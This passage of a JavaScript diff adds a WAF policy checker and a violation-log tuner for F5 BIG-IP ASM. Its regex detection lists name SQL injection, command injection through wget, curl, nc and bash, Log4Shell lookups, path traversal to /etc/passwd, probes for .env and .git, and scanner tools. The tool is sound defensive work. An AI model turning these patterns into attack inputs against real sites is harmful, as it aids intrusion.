+    params: rows(['parameter'], e => ({ name: nm(e), type: xVal(e, 'type') || 'explicit', level: xVal(e, 'level') || '', staging: xBool(xVal(e, 'perform_staging', 'in_staging')), sigCheck: xBool(xVal(e, 'check_signatures', 'attack_signatures_check')), sensitive: xBool(xVal(e, 'is_sensitive', 'sensitive_parameter')), valueType: xVal(e, 'value_type') || '', dataType: xVal(e, 'data_type') || '', overrides: 0 })),
+    filetypes: rows(['file_type', 'filetype'], e => ({ name: nm(e), type: xVal(e, 'type') || 'explicit', allowed: xBool(xVal(e, 'allowed', 'is_allowed')), staging: xBool(xVal(e, 'perform_staging', 'in_staging')) })),
+    headers: rows(['header'], e => ({ name: nm(e), type: xVal(e, 'type') || 'explicit', sigCheck: xBool(xVal(e, 'check_signatures')), mandatory: xBool(xVal(e, 'mandatory')) })),
+    cookies: rows(['cookie'], e => ({ name: nm(e), type: xVal(e, 'type') || 'explicit', staging: xBool(xVal(e, 'perform_staging', 'in_staging')), enforcement: xVal(e, 'enforcement_type', 'enforcement_mode') || '', sigCheck: xBool(xVal(e, 'check_signatures')) })),
+    methods: rows(['method'], e => xVal(e, 'name') || e.text.trim()).filter(Boolean),
+    ips: rows(['ip_address_exception', 'whitelist_ip', 'ip'], e => ({ ip: xVal(e, 'ip_address', 'address') || '', mask: xVal(e, 'ip_mask', 'netmask', 'mask') || '', block: xVal(e, 'block_requests', 'policy_builder_trusted') || '', neverLog: xBool(xVal(e, 'never_log_requests', 'never_log')), ignoreAnomalies: xBool(xVal(e, 'ignore_anomalies')), ignoreIpReputation: xBool(xVal(e, 'ignore_ip_reputation')) })).filter(i => i.ip),
+    trustXff: xBool(txt('trust_xff', 'trust_x_forwarded_for') || undefined), xffHeaders: [], dataGuard: xBool(txt('data_guard_enabled') || (first('data_guard') ? xVal(first('data_guard'), 'enabled') : undefined)),
+    bruteForce: xAll(pol, 'brute_force').length + xAll(pol, 'brute_force_protection').length, loginPages: xAll(pol, 'login_page').length, serverTech: rows(['server_technology'], e => xVal(e, 'name') || e.text.trim()).filter(Boolean),
+    responsePages: xAll(pol, 'response_page').length, botDefense: undefined, threatCampaigns: 0,
+  };
+}
+function readPolicy(text) {
+  const s = String(text || '').replace(/^\uFEFF/, '').trim();
+  if (!s) return { empty: true };
+  if (s[0] === '{' || s[0] === '[') {
+    let j; try { j = JSON.parse(s); } catch (e) { return { error: 'This is not valid JSON: ' + e.message }; }
+    if (Array.isArray(j)) j = j[0] || {};
+    if (!j.policy && !j.enforcementMode && !j['blocking-settings'] && !j.name) return { error: 'This JSON does not look like a WAF policy (no "policy" object).' };
+    return fromJson(j);
+  }
+  if (s[0] === '<') { try { return fromXml(parseXml(s)); } catch (e) { return { error: e.message }; } }
+  return { error: 'Paste a WAF policy exported as JSON or XML.' };
+}
+
+/* ---------- 2. Hardening checks ---------- */
+const ipMaskLen = m => { const p = String(m).split('.').map(Number); if (p.length !== 4 || p.some(x => !(x >= 0 && x <= 255))) return /^\d+$/.test(m) ? +m : 32; let n = 0; for (const x of p) for (let b = 7; b >= 0; b--) if (x >> b & 1) n++; else return n; return n; };
+function checks(P) {
+  const out = [], add = (sev, id, title, detail, fix, tab) => out.push({ sev, id, title, detail, fix: fix || '', tab: tab || 'ov' });
+  const blocking = /^blocking$/i.test(P.mode), transparent = /^transparent$/i.test(P.mode);
+  if (transparent) add('error', 'mode', 'The policy is in transparent mode', 'Violations are logged but nothing is blocked. Move to blocking once false positives are tuned.', 'Set enforcementMode to "blocking".');
+  else if (!P.mode) add('info', '', 'The enforcement mode is not set in this file', `It comes from the template${P.template ? ` (${P.template})` : ''}. The BIG-IP Rapid Deployment template starts in transparent mode.`);
+  if (P.sigStaging) add('warn', 'sigstaging', 'Signature staging is on', 'New and updated attack signatures only alarm until they leave staging, so a new attack can get through for days.', 'Turn off signature staging, or review staged signatures and enforce them.', 'sig');
+  const staged = P.sigs.filter(s => s.staged), off = P.sigs.filter(s => s.enabled === false);
+  if (staged.length) add('warn', '', `${plural(staged.length, 'signature is', 'signatures are')} in staging`, staged.slice(0, 8).map(s => s.id + (s.name ? ` (${s.name})` : '')).join(', ') + (staged.length > 8 ? ' and more' : '') + '.', 'Enforce them once you have checked for false positives.', 'sig');
+  if (off.length) add('info', '', `${plural(off.length, 'signature is', 'signatures are')} turned off`, off.slice(0, 8).map(s => s.id + (s.name ? ` (${s.name})` : '')).join(', ') + (off.length > 8 ? ' and more' : '') + '. Turning a signature off for the whole policy is broad; an override on one URL or parameter is narrower.', '', 'sig');
+  // Signature sets
+  if (P.sets.length && !P.sets.some(s => s.block !== false)) add('error', 'setblock', 'No signature set blocks', `All ${plural(P.sets.length, 'signature set')} are set to alarm only, so attack signatures never block, even in blocking mode.`, 'Set block to true on the signature sets.', 'sig');
+  else for (const s of P.sets.filter(s => s.block === false)) add('warn', 'setblock', `Signature set "${s.name}" does not block`, 'Matches are only logged.', 'Set block to true on this set.', 'sig');
+  if (P.src === 'json' && !P.sets.length) add('info', '', 'No signature sets in this file', 'They come from the template.', '', 'sig');
+  // Violations
+  for (const name of KEY_VIOL) {
+    const v = P.violations.find(x => x.name === name);
+    if (v && v.block === false) add('warn', 'violblock', `${VIOL[name]} does not block`, `${name} is set to ${v.alarm ? 'alarm only' : 'off'}, so requests with it pass${transparent ? ' even after the policy moves to blocking mode' : ' even in blocking mode'}.`, `Set block to true for ${name}.`, 'vio');
+  }
+  const silent = P.violations.filter(v => v.alarm === false && v.block === false);
+  if (silent.length) add('info', '', `${plural(silent.length, 'violation is', 'violations are')} fully off`, silent.map(v => v.name).slice(0, 10).join(', ') + (silent.length > 10 ? ' and more' : '') + '. They are neither logged nor blocked.', '', 'vio');
+  const evOff = P.evasions.filter(e => e.enabled === false), prOff = P.protocols.filter(e => e.enabled === false);
+  if (evOff.length) add('warn', '', `${plural(evOff.length, 'evasion technique check is', 'evasion technique checks are')} off`, evOff.map(e => e.name).join(', ') + '.', 'Turn them on unless the application needs them off.', 'vio');
+  if (prOff.length > 3) add('info', '', `${prOff.length} HTTP protocol compliance checks are off`, prOff.map(e => e.name).slice(0, 8).join(', ') + (prOff.length > 8 ? ' and more' : '') + '.', '', 'vio');
+  // Entities
+  for (const [list, kind, tab] of [[P.urls, 'URL', 'ent'], [P.params, 'parameter', 'ent'], [P.filetypes, 'file type', 'ent'], [P.cookies, 'cookie', 'ent']]) {
+    const w = list.filter(e => e.type === 'wildcard' && e.name === '*');
+    for (const e of w) if (e.staging) add('warn', 'wildstaging', `The wildcard ${kind} "*" is in staging`, `Every ${kind} the policy does not list matches "*". While it is in staging, attack signatures on those ${kind}s only alarm.`, `Set performStaging to false on the wildcard ${kind}.`, tab);
+    for (const e of list.filter(e => e.sigCheck === false)) add('warn', '', `Attack signatures are not checked on ${kind} "${e.name}"`, e.type === 'wildcard' ? `This covers every ${kind} matching "${e.name}".` : '', 'Turn the signature check back on, and use signature overrides for the specific false positives.', tab);
+    const st = list.filter(e => e.staging && !(e.type === 'wildcard' && e.name === '*'));
+    if (st.length > 5) add('info', '', `${st.length} ${kind}s are in staging`, st.slice(0, 6).map(e => e.name).join(', ') + ' and more.', '', tab);
+  }
+  const ft = P.filetypes.filter(f => f.allowed !== false && /^(exe|bat|cmd|com|sh|ps1|dll|msi|vbs|scr|jar|war|bak|old|config|ini|log|sql|swp)$/i.test(f.name));
+  if (ft.length) add('warn', '', `Risky file types are allowed: ${ft.map(f => f.name).join(', ')}`, 'Requests for these extensions often probe for executables, backups or config files.', 'Disallow them unless the application serves them.', 'ent');
+  const pw = P.params.filter(q => SENSITIVE.test(q.name) && q.sensitive !== true && q.type !== 'wildcard');
+  if (pw.length) add('warn', 'sensitive', `${plural(pw.length, 'parameter looks', 'parameters look')} secret but ${pw.length === 1 ? 'is' : 'are'} not masked`, pw.map(q => q.name).join(', ') + '. Their values appear in plain text in the request log.', 'Mark them as sensitive parameters.', 'ent');
+  const bad = P.methods.filter(m => /^(TRACE|TRACK|CONNECT|DEBUG)$/i.test(m));
+  if (bad.length) add('warn', 'methods', `Risky methods are allowed: ${bad.join(', ')}`, 'TRACE and TRACK can reflect cookies back to a script (cross-site tracing); CONNECT and DEBUG are rarely needed by web applications.', 'Remove them from the allowed methods.', 'ent');
+  // Exceptions and trust
+  for (const x of P.ips) {
+    const len = ipMaskLen(x.mask || '255.255.255.255');
+    if (/never/i.test(x.block) && len <= 16) add(len === 0 ? 'error' : 'warn', '', `IP exception ${x.ip}/${len} is never blocked`, `Every request from ${len === 0 ? 'anywhere' : `this /${len} range`} skips blocking${x.neverLog ? ' and is not logged' : ''}. A compromised host or a spoofed address in it gets a free pass.`, 'Narrow the range to the exact scanners or monitoring hosts.', 'ent');
+    else if (x.neverLog && len <= 24) add('info', '', `Requests from ${x.ip}/${len} are never logged`, 'Attacks from this range leave no trace.', '', 'ent');
+  }
+  if (P.trustXff) add(P.xffHeaders.length ? 'info' : 'warn', '', 'The policy trusts X-Forwarded-For', 'The WAF takes the client IP from the X-Forwarded-For header. That is right behind a trusted proxy or CDN, but if clients can reach the virtual server directly they can fake their address to dodge IP rules and exceptions.', 'Trust XFF only when every request comes through a proxy you control.');
+  if (P.dataGuard === false) add('info', '', 'Data Guard is off', 'Credit card numbers, social security numbers and custom patterns in responses are not masked or blocked.');
+  if (P.loginPages && !P.bruteForce) add('info', '', 'Login pages are defined but there is no brute force protection', '');
+  if (/automatic/i.test(P.learning) && blocking) add('info', '', 'Automatic learning is on in blocking mode', 'The policy builder keeps adding entities and relaxing settings from live traffic, including attack traffic it judges trusted. Review its suggestions regularly.');
+  if (!P.violations.length && P.src === 'json') add('info', '', 'No violation settings in this file', 'Alarm and block for each violation come from the template.', '', 'vio');
+  const rank = { error: 0, warn: 1, info: 2 };
+  return out.sort((a, b) => rank[a.sev] - rank[b.sev]);
+}
+
+/* ---------- 3. Hardened copy (JSON policies only) ---------- */
+const FIXES = {
+  mode: { label: 'Set enforcement mode to blocking', run: p => { p.enforcementMode = 'blocking'; } },
+  sigstaging: { label: 'Turn off signature staging', run: p => { p['signature-settings'] = { ...(p['signature-settings'] || {}), signatureStaging: false }; } },
+  setblock: { label: 'Make every signature set block', run: p => { for (const s of arr(p['signature-sets'])) s.block = true; } },
+  violblock: { label: 'Block the key violations (signatures, evasion, protocol, threat campaigns, rating 4-5 and others)', run: p => {
+    const bs = p['blocking-settings'] = p['blocking-settings'] || {}; bs.violations = arr(bs.violations);
+    for (const n of KEY_VIOL) { const v = bs.violations.find(x => x.name === n); if (v) { if (v.block === false) { v.block = true; v.alarm = true; } } }
+  } },
+  wildstaging: { label: 'Take the "*" wildcard URL, parameter, file type and cookie out of staging', run: p => { for (const k of ['urls', 'parameters', 'filetypes', 'cookies']) for (const e of arr(p[k])) if (e.name === '*' && e.performStaging) e.performStaging = false; } },
+  sensitive: { label: 'Mark password-like parameters as sensitive', run: p => { for (const q of arr(p.parameters)) if (SENSITIVE.test(q.name) && q.type !== 'wildcard') q.sensitiveParameter = true; } },
+  methods: { label: 'Remove TRACE, TRACK, CONNECT and DEBUG from allowed methods', run: p => { if (Array.isArray(p.methods)) p.methods = p.methods.filter(m => !/^(TRACE|TRACK|CONNECT|DEBUG)$/i.test(typeof m === 'string' ? m : m.name)); } },
+};
+function harden(P, ids) {
+  if (P.src !== 'json') return null;
+  const j = JSON.parse(JSON.stringify(P.raw)), p = j.policy || j;
+  for (const id of ids) if (FIXES[id]) FIXES[id].run(p);
+  return j;
+}
+function report(P, F) {
+  const sec = (s, h) => { const l = F.filter(f => f.sev === s); return l.length ? `\n## ${h} (${l.length})\n\n` + l.map(f => `- **${f.title}**${f.detail ? `\n  ${f.detail}` : ''}${f.fix ? `\n  Fix: ${f.fix}` : ''}`).join('\n') + '\n' : ''; };
+  return `# WAF policy check: ${P.name}\n\nTemplate: ${P.template || 'not set'}. Enforcement: ${P.mode || 'from the template'}. ${plural(P.urls.length, 'URL')}, ${plural(P.params.length, 'parameter')}, ${plural(P.filetypes.length, 'file type')}, ${plural(P.sets.length, 'signature set')}, ${plural(P.violations.length, 'violation setting')}.\n${sec('error', 'Errors')}${sec('warn', 'Warnings')}${sec('info', 'Notes')}${F.length ? '' : '\nNo findings.\n'}`;
+}
+
+return { VIOL };
+})();
+const { VIOL } = WAF;
+const TUNER = (() => {
+/* ---------- ASM / Advanced WAF violation logs: false positives, attacks, and the narrowest exceptions ----------
+ * Reads the key-value ("Reporting Server"), ArcSight CEF and CSV-with-a-header formats of a remote logging profile.
+ * Requests that trip the same check in the same place form a group. A group is judged from what the log shows, with
+ * the reasons listed; only the person decides. Exceptions are written as the "modifications" that BIG-IP's own
+ * Policy Builder exports, for one check in one place. Nothing here ever switches a check off for the whole policy.
+ */
+const norm = s => String(s).toLowerCase().replace(/[^a-z0-9]+/g, ' ').trim();
+const VIOL_ID = new Map(Object.entries(VIOL).flatMap(([id, t]) => [[norm(t), id], [norm(id), id]]));
+const none = v => { v = String(v ?? '').trim(); return !v || /^(n\/a|none|-)$/i.test(v) ? '' : v; };
+const pct = s => String(s).replace(/%([0-9a-f]{2})/gi, (m, h) => String.fromCharCode(parseInt(h, 16)));
+const url = s => pct(String(s).replace(/\+/g, ' '));
+const b64 = s => { try { return atob(String(s).replace(/[^A-Za-z0-9+/=]/g, '')); } catch { return ''; } };
+const SECRET = /pass(word|wd|phrase)?|pwd|secret|token|otp|\bpin\b|ssn|card|cvv|cvc|api.?key|session|auth/i;
+const list = (s, n) => { s = none(s); if (!s) return []; const p = s.split(',').map(x => x.trim()).filter(Boolean); return n && p.length !== n ? n === 1 ? [s] : [] : p; };
+
+/* The three formats -> one record of named fields each */
+function kvRecord(s) {
+  const o = {}, re = /([a-z_]{2,40})="/gi, end = /"(?=\s*(?:,|$))/g; let m;
+  while ((m = re.exec(s))) {
+    let a = re.lastIndex, e = -1; end.lastIndex = a; let q;
+    while ((q = end.exec(s))) { if (/^"\s*(?:,\s*[a-z_]{2,40}="|,?\s*$)/i.test(s.slice(q.index, q.index + 60)) || q.index + 60 > s.length) { e = q.index; break; } }
+    if (e < 0) { o[m[1].toLowerCase()] = s.slice(a); break; }
+    o[m[1].toLowerCase()] = s.slice(a, e); re.lastIndex = e + 1;
+  }
+  return o;
+}
+const CEF_KEYS = 'dvchost|dvc|cs[1-6]Label|cs[1-6]|cn[1-3]Label|cn[1-3]|deviceCustomDate1Label|deviceCustomDate1|externalId|act|src|spt|dst|dpt|requestMethod|request|app|rt|deviceExternalId|c6a[1-4]Label|c6a[1-4]|msg|suid|suser|cat';
+function cefRecord(s) {
+  const h = []; let i = 0, cur = ''; for (; i < s.length && h.length < 7; i++) { if (s[i] === '\\' && i + 1 < s.length) cur += s[++i]; else if (s[i] === '|') { h.push(cur); cur = ''; } else cur += s[i]; }
+  if (h.length < 7) return null;
+  const x = s.slice(i), re = new RegExp(`(?:^|\\s)(${CEF_KEYS})=`, 'g'), at = []; let m;
+  while ((m = re.exec(x))) { at.push([m[1], m.index, re.lastIndex]); if (m[1] === 'cs3') break; }
+  const f = {}; at.forEach(([k, , b], j) => { f[k] = x.slice(b, j + 1 < at.length ? at[j + 1][1] : x.length).trim().replace(/\\([=|\\])/g, '$1'); });
+  const o = {}; for (const k of Object.keys(f)) if (/Label$/.test(k)) o[f[k]] = f[k.slice(0, -5)] || '';
+  if (f.cs3 && !o.full_request) o.full_request = f.cs3;
+  const sig = /^\d{6,}$/.test(h[4]);
+  return { policy_name: o.policy_name, vs_name: o.http_class_name, support_id: f.externalId, request_status: f.act, response_code: o.response_code, ip_client: f.src, method: f.requestMethod, protocol: f.app, date_time: f.rt, uri: f.request, request: o.full_request, geo_location: o.geo_location, ip_address_intelligence: o.ip_address_intelligence, x_forwarded_for_header_value: o.x_forwarded_for_header_value, attack_type: o.attack_type, username: f.suser, violation_rating: o.violation_rating, threat_campaign_names: o.threat_campaign_names, sig_ids: sig ? h[4] : '', sig_names: sig ? h[5] : '', violations: sig ? 'Attack signature detected' : /^successful request$/i.test(h[4]) ? '' : h[5], sub_violations: o.sub_violations };
+}
+function csvRows(t) { const rows = []; let r = [], c = '', q = false; for (let i = 0; i < t.length; i++) { const x = t[i]; if (q) { if (x === '"') { if (t[i + 1] === '"') { c += '"'; i++; } else q = false; } else c += x; } else if (x === '"') q = true; else if (x === ',') { r.push(c); c = ''; } else if (x === '\n') { r.push(c); rows.push(r); r = []; c = ''; } else if (x !== '\r') c += x; } if (c || r.length) { r.push(c); rows.push(r); } return rows; }
+function records(text) {
+  const t = String(text).replace(/\r\n?/g, '\n').replace(/^\uFEFF/, ''), out = []; let skipped = 0;
+  const first = t.slice(0, 4000).split('\n')[0];
+  if (/(^|,)"?ip_client"?(,|$)/i.test(first)) { const [head, ...rows] = csvRows(t), k = head.map(x => x.trim().toLowerCase()); for (const r of rows) if (r.length > 1) out.push(Object.fromEntries(k.map((n, i) => [n, r[i] || '']))); return { out, skipped }; }
+  let cur = '', cef = false;
+  const flush = () => { if (!cur) return; const r = cef ? cefRecord(cur.slice(cur.indexOf('CEF:'))) : kvRecord(cur); if (r && (r.ip_client !== undefined || r.violations !== undefined || r.support_id !== undefined)) out.push(r); else skipped++; cur = ''; };
+  for (const l of t.split('\n')) {                            // F5's documents wrap a record over lines: put it together again
+    if (!l.trim()) continue;
+    const isCef = /CEF:\d{1,2}\|F5\|/.test(l), isKv = /[a-z_]{2,40}="/i.test(l), open = !!cur && !cef && !/"$/.test(cur), top = /^\s*(?:<\d{1,3}>|[A-Z][a-z]{2}\s{1,2}\d{1,2} \d\d:)/.test(l);
+    if (isCef || isKv && (/ASM:|unit_hostname="/.test(l) || !open)) { flush(); cur = l.trimEnd(); cef = isCef; }
+    else if (cur && (open || cef) && !top) cur += ` ${l.trim()}`;
+    else if (!/^\s*<\d{1,3}>\w{3}\s{1,2}\d{1,2} [\d:]{8} \S{1,255}\s*$/.test(l)) { flush(); skipped++; }
+  }
+  flush(); return { out, skipped };
+}
+
+/* Violation details: which signature matched where */
+function details(x) {
+  const out = []; if (!x || !/<violation>/.test(x)) return out;
+  const tag = (s, t) => { const a = s.indexOf(`<${t}>`), b = a < 0 ? -1 : s.indexOf(`</${t}>`, a); return b < 0 ? '' : s.slice(a + t.length + 2, b).trim(); }, each = (s, t) => { const l = []; let p = 0; for (;;) { const a = s.indexOf(`<${t}>`, p), b = a < 0 ? -1 : s.indexOf(`</${t}>`, a); if (b < 0) return l; l.push(s.slice(a + t.length + 2, b)); p = b; } };
+  const word = s => { const d = /^[A-Za-z0-9+/]+={0,2}$/.test(s) && s.length % 4 === 0 ? b64(s) : ''; return d && /^[\x20-\x7e]+$/.test(d) ? d : s; };
+  for (const v of each(x, 'violation')) {
+    const viol = tag(v, 'viol_name'), ctx = tag(v, 'context'), pd = tag(v, 'parameter_data') || v, name = tag(pd, 'name') || tag(v, 'parameter_name'), hd = tag(v, 'header_name'), ck = tag(v, 'cookie_name'), place = ctx === 'parameter' || name ? { in: 'param', name: word(name) } : hd || ctx === 'header' ? { in: 'header', name: word(hd) } : ck || ctx === 'cookie' ? { in: 'cookie', name: word(ck) } : null;
+    const S = each(v, 'sig_data'); if (!S.length) out.push({ viol, sig: '', place, match: '' });
+    for (const s of S) {
+      const kw = tag(s, 'kw_data'), buf = b64(tag(kw, 'buffer')), off = +tag(kw, 'offset') || 0, len = +tag(kw, 'length') || 0; let p = place && place.name ? place : null;
+      if (!p && buf) {                                         // the buffer is the request text around the match: read back to its name
+        const before = buf.slice(0, off + 1), line = before.slice(before.lastIndexOf('\n') + 1), h = /^([A-Za-z][\w-]{1,60}):/.exec(line) || /^([A-Za-z][\w-]{1,60}): /.exec(buf.slice(buf.lastIndexOf('\n', off) + 1)), a = /(?:^|[?&])([\w.[\]-]{1,120})=[^&]*$/.exec(line);
+        p = h && !/^https?$/i.test(h[1]) ? { in: /^cookie$/i.test(h[1]) ? 'cookie' : 'header', name: /^cookie$/i.test(h[1]) ? (/(?:^|;\s*|:\s*)([\w.-]{1,80})=[^;]*$/.exec(line) || [])[1] || '' : h[1] } : a ? { in: 'param', name: url(a[1]) } : null;
+      }
+      out.push({ viol: viol || 'VIOL_ATTACK_SIGNATURE', sig: tag(s, 'sig_id'), place: p, match: buf.slice(off, off + Math.min(len, 80)) });
+    }
+  }
+  return out;
+}
+
+/* What an attack looks like. Bounded patterns: they run on text an attacker wrote. */
+const PAYLOADS = [
+  [/\bunion(?:[\s(+]|\/\*[^*]{0,20}\*\/){1,4}(?:(?:all|distinct)(?:[\s(+]|\/\*[^*]{0,20}\*\/){1,4})?select\b/i, 'SQL injection (UNION SELECT)'], [/['"]\s{0,4}(?:or|and)\s{1,4}['"]?\w{1,9}['"]?\s{0,4}=\s{0,4}['"]?\w/i, 'SQL injection (always-true test)'], [/;\s{0,4}(?:drop|delete|insert|update|exec)\s{1,4}\w/i, 'a second SQL statement'], [/\b(?:sleep|benchmark|extractvalue|updatexml)\s{0,2}\(|\bwaitfor\s{1,4}delay\b|\bxp_cmdshell\b|\binformation_schema\b/i, 'a database probe'],
+  [/(?:\.\.[\\/]){2}|\/etc\/(?:passwd|shadow)|\bwin\.ini\b|\bphp:\/\/|\bfile:\/\/\//i, 'path traversal'], [/<script\b|\bon(?:error|load|mouseover)\s{0,4}=\s{0,4}['"(\w]|\bjavascript:\s{0,4}\w/i, 'script injection'],
+  [/[;|`]\s{0,4}(?:cat|wget|curl|nc|bash|sh|whoami|powershell|ping)\s|\$\(\s{0,4}(?:cat|id|curl|wget)\b/i, 'command injection'], [/\$\{\s{0,4}(?:jndi|lower|upper|env|sys|::-)/i, 'a Log4Shell lookup'], [/java\.lang\.(?:Runtime|ProcessBuilder)|#_memberAccess|\bognl\b/i, 'Java code injection'],
+];
+const PROBE = /\/\.(?:env|git|aws|svn|htaccess)\b|\/wp-(?:login|admin|config)|\/phpmyadmin|\/cgi-bin\/|\/actuator\b|\/vendor\/phpunit|\/etc\/passwd|\.(?:bak|sql|old)$/i;
+const SCANNER = /sqlmap|nikto|nmap|masscan|acunetix|nessus|openvas|dirbuster|gobuster|feroxbuster|wpscan|zgrab|nuclei|burp|havij|w3af/i;
+const stamp = s => { s = none(s); if (!s) return NaN; const t = Date.parse(/^\d{4}-\d\d-\d\d[ T]\d\d:\d\d:\d\d$/.test(s) ? `${s.replace(' ', 'T')}Z` : /^[A-Z][a-z]{2} \d/.test(s) ? `${s} UTC` : s); return Number.isFinite(t) ? t : NaN; };
+
+function readEvent(r, i) {
+  const raw = String(r.request || '').replace(/\\r/g, '\r').replace(/\\n/g, '\n').replace(/\\t/g, ' ').replace(/%22/g, '"').slice(0, 200000), cut = raw.search(/\r?\n\r?\n/), head = cut < 0 ? raw : raw.slice(0, cut), body = cut < 0 ? '' : raw.slice(cut).replace(/^[\r\n]+/, ''), lines = head.split(/\r?\n/), l0 = /^([A-Z]{2,20}) (\S+)/.exec(lines[0]) || [];
+  const headers = lines.slice(1).map(l => { const c = l.indexOf(':'); return c < 1 ? null : [l.slice(0, c).trim(), l.slice(c + 1).trim()]; }).filter(Boolean), hdr = n => (headers.find(h => h[0].toLowerCase() === n) || [])[1] || '';
+  const target = l0[2] || none(r.uri) || '/', path = pct(target.replace(/^https?:\/\/[^/]*/i, '').split(/[?#]/)[0] || '/').slice(0, 2000), qs = none(r.query_string) || (target.includes('?') ? target.slice(target.indexOf('?') + 1) : '');
+  const type = hdr('content-type').toLowerCase(), parts = (s, where) => s.split('&').filter(Boolean).slice(0, 400).map(p => { const e = p.indexOf('='); return { n: url(e < 0 ? p : p.slice(0, e)).slice(0, 200), v: e < 0 ? '' : url(p.slice(e + 1)).slice(0, 20000), where }; });
+  const params = [...parts(qs, 'query'), ...(/urlencoded/.test(type) ? parts(body, 'body') : [])], ids = list(r.sig_ids), staged = list(r.staged_sig_ids);
+  const nm = (s, l) => { const n = list(pct(none(s)), l.length); return l.map((id, j) => ({ id: /^\d{1,12}$/.test(id) ? id : '', name: (n[j] || '').slice(0, 200) })).filter(x => x.id); };
+  const agent = hdr('user-agent').slice(0, 300), text = `${path}\n${params.map(p => `${p.n} ${p.v}`).join('\n')}\n${/urlencoded/.test(type) ? '' : pct(body).slice(0, 20000)}\n${agent}\n${pct(hdr('referer')).slice(0, 2000)}`, twice = pct(text);
+  const D = details(pct(String(r.violation_details || '')).includes('<violation>') ? pct(String(r.violation_details)) : String(r.violation_details || ''));
+  const viols = [...new Set([...list(r.violations).map(v => VIOL_ID.get(norm(v)) || v.slice(0, 100)), ...D.map(d => d.viol).filter(Boolean)])], rate = /^[0-5]$/.test(none(r.violation_rating)) ? +r.violation_rating : null, S = nm(r.sig_names, ids); for (const d of D) if (/^\d{1,12}$/.test(d.sig) && !S.some(s => s.id === d.sig)) S.push({ id: d.sig, name: '' });
+  const ev = { i, id: none(r.support_id).slice(0, 40), at: stamp(r.date_time), ip: none(r.ip_client).slice(0, 60), xff: none(r.x_forwarded_for_header_value).split(',')[0].trim().slice(0, 60), method: (none(r.method) || l0[1] || 'GET').slice(0, 20), path, status: (none(r.request_status) || '').toLowerCase().slice(0, 20), code: none(r.response_code).slice(0, 4), rating: rate || null, viols, sub: list(r.sub_violations).map(x => (x.includes(':') ? x.slice(x.indexOf(':') + 1) : x).slice(0, 120)), sigs: S, staged: nm(r.staged_sig_names, staged), camp: list(pct(none(r.threat_campaign_names))).map(x => x.slice(0, 120)), policy: none(r.policy_name).slice(0, 200), vs: none(r.vs_name).slice(0, 200), geo: none(r.geo_location).slice(0, 60), ipi: none(r.ip_address_intelligence).slice(0, 120), user: none(r.username).slice(0, 80), agent: dropSecrets(agent), host: hdr('host').slice(0, 200), json: /json/.test(type), proto: /https/i.test(none(r.protocol)) ? 'https' : 'http', details: D,
+    len: { url: path.length, qs: qs.length, body: Math.max(body.length, +hdr('content-length') || 0), all: raw.length }, bad: [...new Set([...PAYLOADS.filter(([re]) => re.test(text) || re.test(twice)).map(p => p[1]), ...(PROBE.test(path) ? [`a probe for ${path.slice(0, 60)}`] : []), ...(SCANNER.test(agent) ? [`the scanner ${SCANNER.exec(agent)[0]}`] : [])])] };
+  // Values stay only for parameters that do not hold a secret; cookies and other headers are not kept at all.
+  ev.params = params.map(p => ({ n: p.n, where: p.where, len: p.v.length, odd: /[^\w.@ ,:/-]/.test(p.v), chars: [...new Set(p.v.replace(/[\w.\-\s]/g, ''))].slice(0, 40).join(''), v: SECRET.test(p.n) ? '[hidden]' : dropSecrets(p.v).slice(0, 300) }));
+  for (const d of D) d.match = d.place && SECRET.test(d.place.name) || d.place && d.place.in === 'cookie' ? '' : dropSecrets(d.match);
+  return ev;
+}
+function readLog(text) {
+  const { out, skipped } = records(text), E = out.slice(0, 100000).map(readEvent), ips = new Set(E.map(e => e.ip)), proxied = ips.size <= 2 && new Set(E.map(e => e.xff).filter(Boolean)).size > ips.size;
+  for (const e of E) e.who = proxied && e.xff ? e.xff : e.ip || e.xff || 'unknown';
+  // A client that trips many different signatures, or probes many pages, is a scanner whatever each request looks like.
+  const by = new Map(); for (const e of E) { const c = by.get(e.who) || by.set(e.who, { sigs: new Set(), bad: 0, n: 0, paths: new Set() }).get(e.who); c.n++; for (const s of [...e.sigs, ...e.staged]) c.sigs.add(s.id); if (e.bad.length) { c.bad++; c.paths.add(e.path); } }
+  for (const e of E) { const c = by.get(e.who); e.scan = e.who !== 'unknown' && (c.sigs.size >= 5 && c.bad >= 2 || c.bad >= 4 && c.paths.size >= 3); e.attack = [...(e.camp.length ? [`threat campaign ${e.camp[0]}`] : []), ...e.bad, ...(e.scan ? ['a client that tries many attacks'] : []), ...(e.ipi ? [`IP intelligence: ${e.ipi}`] : [])]; }
+  return { events: E, skipped, cut: out.length > 100000, proxied, clients: by.size };
+}
+
+/* Groups */
+const ext = p => { const f = p.slice(p.lastIndexOf('/') + 1), d = f.lastIndexOf('.'); return d < 0 || d === f.length - 1 ? 'no_ext' : f.slice(d + 1).toLowerCase().slice(0, 30); };
+const shape = p => p.replace(/\/(?:\d+|[0-9a-f]{8}-[0-9a-f-]{27}|[0-9a-f]{16,64})(?=\/|$)/gi, '/*');
+const LEN = { VIOL_URL_LENGTH: ['url', 'checkUrlLength', 'urlLength', 'URL'], VIOL_QUERY_STRING_LENGTH: ['qs', 'checkQueryStringLength', 'queryStringLength', 'query string'], VIOL_POST_DATA_LENGTH: ['body', 'checkPostDataLength', 'postDataLength', 'body'], VIOL_REQUEST_LENGTH: ['all', 'checkRequestLength', 'requestLength', 'request'] };
+const PARAM = /^VIOL_PARAMETER/, FOLLOW = /^VIOL_RATING_/, nameOf = v => Object.hasOwn(VIOL, v) ? VIOL[v] : v, sized = v => Object.hasOwn(LEN, v);
+function placeOf(e, s) {
+  const d = e.details.find(x => x.sig === s.id && x.place && x.place.name); if (d) return { ...d.place, match: d.match };
+  const m = /\((parameter|headers?|uri|url|cookie)\)/i.exec(s.name), k = m ? m[1].toLowerCase() : '', odd = e.params.filter(p => p.odd), one = odd.length === 1 ? odd[0] : e.params.length === 1 ? e.params[0] : null;
+  if (k.startsWith('header') || /^automated client access|user-agent/i.test(s.name)) return /^automated client access|user-agent/i.test(s.name) ? { in: 'header', name: 'User-Agent', guess: true } : { in: 'header', name: '' };
+  if (k === 'uri' || k === 'url') return { in: 'url', name: '' }; if (k === 'cookie') return { in: 'cookie', name: '' };
+  return one ? { in: 'param', name: one.n, guess: true } : { in: k ? 'param' : e.json ? 'json' : '', name: '' };
+}
+function findings(e) {
+  const out = [], p = shape(e.path), sig = (s, staged) => { const at = e.at_ && e.at_[s.id] || placeOf(e, s); out.push({ key: `s${s.id}|${at.in}|${at.name}|${p}`, kind: 'sig', sig: s, at, path: p, staged }); };
